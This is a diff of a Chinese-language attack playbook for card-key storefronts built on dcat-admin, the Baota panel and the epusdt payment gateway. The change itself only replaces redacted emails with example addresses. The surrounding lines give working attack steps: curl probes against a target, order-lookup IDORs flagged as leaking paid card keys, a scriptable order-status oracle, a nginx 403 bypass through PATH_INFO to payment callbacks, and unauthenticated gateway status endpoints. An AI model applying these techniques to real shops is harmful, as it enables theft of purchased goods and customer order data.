@@ -48,7 +48,7 @@ curl -sk https://TARGET/savior/auth/login | rg -i 'dcat-admin|独角|username'
 # 订单查询 IDOR（常无 search_pwd）
 # POST /search-order-by-sn     order_sn=...
 # POST /search-order-by-email  email=...   # 高危：已付单可直接出卡密
-# 短数字 QQ 常命中：<EMAIL-REDACTED> / <EMAIL-REDACTED> / <EMAIL-REDACTED>
+# 短数字 QQ 常命中：user@example.com / user@example.com / user@example.com
 # 订单状态 oracle（JSON，可脚本化）
 # GET /check-order-status/{SN}  → {"code":400000}=wait / 200=success / 400001=expired
 # 卡密导出
@@ -85,7 +85,7 @@ curl -sk https://TARGET/pay/yipay/notify_url
 - 宝塔 `:8888`：`/password` `/site` `/system` `/api` **302→/login 无 Set-Cookie = 假阳性**；真入口应直接出登录表单或带 session cookie
 - 本机 IP 被风控后前台超时 ≠ 站挂：换代理/Host 头打源 IP；apex/公司站可能仍通
 - 创建订单 `by_amount=0/-1` 常被拒；不要把「能进 bill 页」当成已支付
-- **邮箱 IDOR 命中 ≠ 已付卡密**：`<EMAIL-REDACTED>` 等短 QQ 常拉出「已过期」单+SN，页面有「卡密」文案但无 `data-clipboard-text`。只有已付且剪贴属性有值才算出卡——别把过期单清单报成用户数据
+- **邮箱 IDOR 命中 ≠ 已付卡密**：`user@example.com` 等短 QQ 常拉出「已过期」单+SN，页面有「卡密」文案但无 `data-clipboard-text`。只有已付且剪贴属性有值才算出卡——别把过期单清单报成用户数据
 - **nginx 403 × PATH_INFO**：`/pay/epusdt/notify_url` 被 nginx 403 时，`/index.php/pay/epusdt/notify_url` 常打到 PHP。GET 缺签回纯文本 `fail`=回调活只差签名；POST 空体可能 500 但 `APP_DEBUG=false` 只回 Laravel Nunito「Server Error」不吐栈——别当 Ignition 泄源码
 - **Hyper `pay-gateway` 跳 epusdt 柜台**：`/pay-gateway/%252Fpay%252Fepusdt/epusdt/{SN}` → 302 `/pay/epusdt/epusdt/{SN}` → 柜台 HTML。扮 `id="order-trade-id"`（形如 `202609281790535793442162`）和收款地址
 - **epusdt 柜台查单常无鉴权**：`GET https://GATEWAY/pay/check-status/{trade_id}` → `{status:1|3}`；`GET /pay/display-order-id/{trade_id}` → `{display_order_id, site_host}`。写面 POST 同路 405，`/api/v1/order/*` 仍要签名。邻近 trade_id ±几步常空——别盲枚。详见 `references/epusdt-unauth-check-status.md`
